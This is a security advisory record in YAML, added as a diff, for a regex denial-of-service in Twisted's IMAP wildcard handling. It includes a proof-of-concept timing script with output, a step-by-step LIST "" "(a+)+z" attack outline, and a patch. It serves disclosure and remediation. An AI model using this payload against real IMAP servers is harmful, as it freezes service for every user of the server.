@@ -1,0 +1,276 @@
+advisory_id: twisted/PYSEC-2026-4304
+datasource_id: pypa/twisted/PYSEC-2026-4304
+datasource_url: https://github.com/pypa/advisory-database/blob/main/vulns/twisted/PYSEC-2026-4304.yaml
+aliases:
+  - CVE-2026-106454
+  - GHSA-8pqf-f4m5-798g
+  - PYSEC-2026-4304
+summary: |
+  Twisted: IMAP wildcardToRegexp() ReDoS
+  ### Summary
+  `wildcardToRegexp()` in `twisted/mail/imap4.py` converts IMAP LIST/LSUB wildcard patterns to Python regular expressions.  It substitutes the two IMAP wildcards (`*` → `(?:.*?)` and `%` → `(?:(?:[^\\/])*?)`) but passes every other character through unchanged to `re.compile()`.  This means that an authenticated IMAP client can send a quoted pattern string containing arbitrary regex syntax - including catastrophic-backtracking constructs such as `(a+)+z`.
+
+  Because Twisted runs a cooperative, single-threaded reactor, a blocking regex match freezes **all** I/O on the server for the duration of the match.
+
+  ---
+
+  ## Vulnerable Code
+
+  ### `twisted/mail/imap4.py`
+
+  ```python
+  # line 4595
+  def wildcardToRegexp(wildcard, delim=None):
+      wildcard = wildcard.replace("*", "(?:.*?)")
+      if delim is None:
+          wildcard = wildcard.replace("%", "(?:.*?)")
+      else:
+          wildcard = wildcard.replace("%", "(?:(?:[^%s])*?)" % re.escape(delim))
+      return re.compile(wildcard, re.I)   # ← user input compiled verbatim
+  ```
+
+  ```python
+  # line 4993
+  class MemoryAccountWithoutNamespaces:
+      def listMailboxes(self, ref, wildcard):
+          ref = self._inferiorNames(_parseMbox(ref.upper()))
+          wildcard = wildcardToRegexp(wildcard, "/")   # ← user-supplied wildcard
+          return [(i, self.mailboxes[i]) for i in ref if wildcard.match(i)]
+  ```
+  ---
+
+  ### Proof of Concept
+
+  ```python
+  from twisted.mail.imap4 import wildcardToRegexp
+  import time
+
+  rx = wildcardToRegexp("(a+)+z", "/")
+  for n in [20, 22, 24, 26, 28]:
+      victim = "a" * n
+      t0 = time.perf_counter()
+      rx.match(victim)
+      print(f"n={n}: {time.perf_counter() - t0:.3f}s")
+  ```
+
+  **Output on Twisted 25.5.0:**
+
+  ```
+  [*] Compiled regex: '(a+)+z'
+  [*] Note: metacharacters ( ) + ? are NOT escaped - they go straight to re.compile()
+
+      n        time
+    ---  ----------
+     20       0.153s
+     22       0.651s
+     24       2.941s
+     26      14.545s
+     28      55.019s
+  ```
+
+  Timing doubles roughly every two characters (exponential growth), confirming catastrophic backtracking.
+
+  ---
+
+  ## Impact
+
+  Twisted's reactor is single-threaded and cooperative.  A blocking `re.match()` call suspends the entire event loop - no other connection can be accepted, read, or written while the match runs.  A single authenticated LIST command with a 28-character target mailbox name can stall the server for ~55 seconds.
+
+  An attacker who can register an account (or obtain credentials through other means) can:
+
+  1. `CREATE` a mailbox whose name is an exponential-blowup trigger string.
+  2. Issue `LIST "" "(a+)+z"` (or equivalent ReDoS pattern).
+  3. Repeat at ~1-minute intervals to keep the server permanently unavailable.
+
+  No exploit code or special privileges beyond an IMAP login are required.
+
+  ---
+
+  ## Fix
+
+  Escape non-wildcard characters before compiling:
+
+  ```python
+  def wildcardToRegexp(wildcard, delim=None):
+      # Split on the two IMAP wildcards, escape everything else
+      parts = re.split(r'([*%])', wildcard)
+      result = []
+      for p in parts:
+          if p == '*':
+              result.append('(?:.*?)')
+          elif p == '%':
+              if delim is None:
+                  result.append('(?:.*?)')
+              else:
+                  result.append('(?:(?:[^%s])*?)' % re.escape(delim))
+          else:
+              result.append(re.escape(p))   # ← escape all other characters
+      return re.compile(''.join(result), re.I)
+  ```
+
+  Alternatively, apply `re.escape()` to the entire wildcard first, then substitute the (now-escaped) `\*` and `\%` tokens back with their regex equivalents.
+impacted_packages:
+  - purl: pkg:pypi/twisted
+    affected_versions: vers:pypi/1.0.1|1.0.3|1.0.4|1.0.5|1.0.6|1.0.7|1.1.0|1.1.1|1.2.0|2.1.0|2.4.0|2.5.0|8.0.0|8.0.1|8.1.0|8.2.0|9.0.0|10.0.0|10.1.0|10.2.0|11.0.0|11.1.0|12.0.0|12.1.0|12.2.0|12.3.0|13.0.0|13.1.0|13.2.0|14.0.0|14.0.1|14.0.2|15.0.0|15.1.0|15.2.0|15.2.1|15.3.0|15.4.0|15.5.0|16.0.0|16.1.0|16.1.1|16.2.0|16.3.0|16.3.1|16.3.2|16.4.0|16.4.1|16.5.0rc1|16.5.0rc2|16.5.0|16.6.0rc1|16.6.0|16.7.0rc1|16.7.0rc2|17.1.0rc1|17.1.0|17.5.0|17.9.0rc1|17.9.0|18.4.0rc1|18.4.0|18.7.0rc1|18.7.0rc2|18.7.0|18.9.0rc1|18.9.0|19.2.0rc1|19.2.0rc2|19.2.0|19.2.1|19.7.0rc1|19.7.0|19.10.0rc1|19.10.0|20.3.0rc1|20.3.0|21.2.0rc1|21.2.0|21.7.0rc1|21.7.0rc2|21.7.0rc3|21.7.0|22.1.0rc1|22.1.0|22.2.0rc1|22.2.0|22.4.0rc1|22.4.0|22.8.0rc1|22.8.0|22.10.0rc1|22.10.0|23.8.0rc1|23.8.0|23.10.0rc1|23.10.0|24.2.0rc1|24.3.0|24.7.0rc1|24.7.0rc2|24.7.0|24.10.0rc1|24.10.0|24.11.0rc1|24.11.0rc2|24.11.0|25.5.0rc1|25.5.0
+    fixed_versions:
+    affected_packages:
+      - pkg:pypi/twisted@1.0.1
+      - pkg:pypi/twisted@1.0.3
+      - pkg:pypi/twisted@1.0.4
+      - pkg:pypi/twisted@1.0.5
+      - pkg:pypi/twisted@1.0.6
+      - pkg:pypi/twisted@1.0.7
+      - pkg:pypi/twisted@1.1.0
+      - pkg:pypi/twisted@1.1.1
+      - pkg:pypi/twisted@1.2.0
+      - pkg:pypi/twisted@2.1.0
+      - pkg:pypi/twisted@2.4.0
+      - pkg:pypi/twisted@2.5.0
+      - pkg:pypi/twisted@8.0.0
+      - pkg:pypi/twisted@8.0.1
+      - pkg:pypi/twisted@8.1.0
+      - pkg:pypi/twisted@8.2.0
+      - pkg:pypi/twisted@9.0.0
+      - pkg:pypi/twisted@10.0.0
+      - pkg:pypi/twisted@10.1.0
+      - pkg:pypi/twisted@10.2.0
+      - pkg:pypi/twisted@11.0.0
+      - pkg:pypi/twisted@11.1.0
+      - pkg:pypi/twisted@12.0.0
+      - pkg:pypi/twisted@12.1.0
+      - pkg:pypi/twisted@12.2.0
+      - pkg:pypi/twisted@12.3.0
+      - pkg:pypi/twisted@13.0.0
+      - pkg:pypi/twisted@13.1.0
+      - pkg:pypi/twisted@13.2.0
+      - pkg:pypi/twisted@14.0.0
+      - pkg:pypi/twisted@14.0.1
+      - pkg:pypi/twisted@14.0.2
+      - pkg:pypi/twisted@15.0.0
+      - pkg:pypi/twisted@15.1.0
+      - pkg:pypi/twisted@15.2.0
+      - pkg:pypi/twisted@15.2.1
+      - pkg:pypi/twisted@15.3.0
+      - pkg:pypi/twisted@15.4.0
+      - pkg:pypi/twisted@15.5.0
+      - pkg:pypi/twisted@16.0.0
+      - pkg:pypi/twisted@16.1.0
+      - pkg:pypi/twisted@16.1.1
+      - pkg:pypi/twisted@16.2.0
+      - pkg:pypi/twisted@16.3.0
+      - pkg:pypi/twisted@16.3.1
+      - pkg:pypi/twisted@16.3.2
+      - pkg:pypi/twisted@16.4.0
+      - pkg:pypi/twisted@16.4.1
+      - pkg:pypi/twisted@16.5.0rc1
+      - pkg:pypi/twisted@16.5.0rc2
+      - pkg:pypi/twisted@16.5.0
+      - pkg:pypi/twisted@16.6.0rc1
+      - pkg:pypi/twisted@16.6.0
+      - pkg:pypi/twisted@16.7.0rc1
+      - pkg:pypi/twisted@16.7.0rc2
+      - pkg:pypi/twisted@17.1.0rc1
+      - pkg:pypi/twisted@17.1.0
+      - pkg:pypi/twisted@17.5.0
+      - pkg:pypi/twisted@17.9.0rc1
+      - pkg:pypi/twisted@17.9.0
+      - pkg:pypi/twisted@18.4.0rc1
+      - pkg:pypi/twisted@18.4.0
+      - pkg:pypi/twisted@18.7.0rc1
+      - pkg:pypi/twisted@18.7.0rc2
+      - pkg:pypi/twisted@18.7.0
+      - pkg:pypi/twisted@18.9.0rc1
+      - pkg:pypi/twisted@18.9.0
+      - pkg:pypi/twisted@19.2.0rc1
+      - pkg:pypi/twisted@19.2.0rc2
+      - pkg:pypi/twisted@19.2.0
+      - pkg:pypi/twisted@19.2.1
+      - pkg:pypi/twisted@19.7.0rc1
+      - pkg:pypi/twisted@19.7.0
+      - pkg:pypi/twisted@19.10.0rc1
+      - pkg:pypi/twisted@19.10.0
+      - pkg:pypi/twisted@20.3.0rc1
+      - pkg:pypi/twisted@20.3.0
+      - pkg:pypi/twisted@21.2.0rc1
+      - pkg:pypi/twisted@21.2.0
+      - pkg:pypi/twisted@21.7.0rc1
+      - pkg:pypi/twisted@21.7.0rc2
+      - pkg:pypi/twisted@21.7.0rc3
+      - pkg:pypi/twisted@21.7.0
+      - pkg:pypi/twisted@22.1.0rc1
+      - pkg:pypi/twisted@22.1.0
+      - pkg:pypi/twisted@22.2.0rc1
+      - pkg:pypi/twisted@22.2.0
+      - pkg:pypi/twisted@22.4.0rc1
+      - pkg:pypi/twisted@22.4.0
+      - pkg:pypi/twisted@22.8.0rc1
+      - pkg:pypi/twisted@22.8.0
+      - pkg:pypi/twisted@22.10.0rc1
+      - pkg:pypi/twisted@22.10.0
+      - pkg:pypi/twisted@23.8.0rc1
+      - pkg:pypi/twisted@23.8.0
+      - pkg:pypi/twisted@23.10.0rc1
+      - pkg:pypi/twisted@23.10.0
+      - pkg:pypi/twisted@24.2.0rc1
+      - pkg:pypi/twisted@24.3.0
+      - pkg:pypi/twisted@24.7.0rc1
+      - pkg:pypi/twisted@24.7.0rc2
+      - pkg:pypi/twisted@24.7.0
+      - pkg:pypi/twisted@24.10.0rc1
+      - pkg:pypi/twisted@24.10.0
+      - pkg:pypi/twisted@24.11.0rc1
+      - pkg:pypi/twisted@24.11.0rc2
+      - pkg:pypi/twisted@24.11.0
+      - pkg:pypi/twisted@25.5.0rc1
+      - pkg:pypi/twisted@25.5.0
+    fixed_packages: []
+    fixed_in_commits: []
+    introduced_in_commits: []
+  - purl: pkg:github/twisted/twisted
+    affected_versions:
+    fixed_versions:
+    affected_packages: []
+    fixed_packages: []
+    fixed_in_commits:
+      - vcs_url: https://github.com/twisted/twisted
+        commit: 2f8a3c29246f4eb324690e06a9767a11dc4aec9f
+        patch_text:
+    introduced_in_commits: []
+severities:
+  - score: '4.3'
+    scoring_system: cvssv3.1
+    scoring_elements: CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:N/I:N/A:L
+    published_at:
+    url: https://github.com/pypa/advisory-database/blob/main/vulns/twisted/PYSEC-2026-4304.yaml
+weaknesses: []
+references:
+  - url: https://github.com/advisories/GHSA-8pqf-f4m5-798g
+    reference_type:
+    reference_id:
+  - url: https://github.com/twisted/twisted
+    reference_type:
+    reference_id:
+  - url: https://github.com/twisted/twisted/commit/2f8a3c29246f4eb324690e06a9767a11dc4aec9f
+    reference_type:
+    reference_id:
+  - url: https://github.com/twisted/twisted/pull/12788
+    reference_type:
+    reference_id:
+  - url: https://github.com/twisted/twisted/security/advisories/GHSA-8pqf-f4m5-798g
+    reference_type:
+    reference_id:
+  - url: https://pypi.org/project/twisted
+    reference_type:
+    reference_id:
+  - url: https://nvd.nist.gov/vuln/detail/CVE-2026-106454
+    reference_type:
+    reference_id: CVE-2026-106454
+exploits: []
+status: Published
+date_published: '2026-10-15 10:22:47.969401+00:00'
+computed_metrics:
+  precedence: 500
+  is_curation: no
+  exploitability: '0.5'
+  weighted_severity: '3.9'
+  risk_score: '1.9'
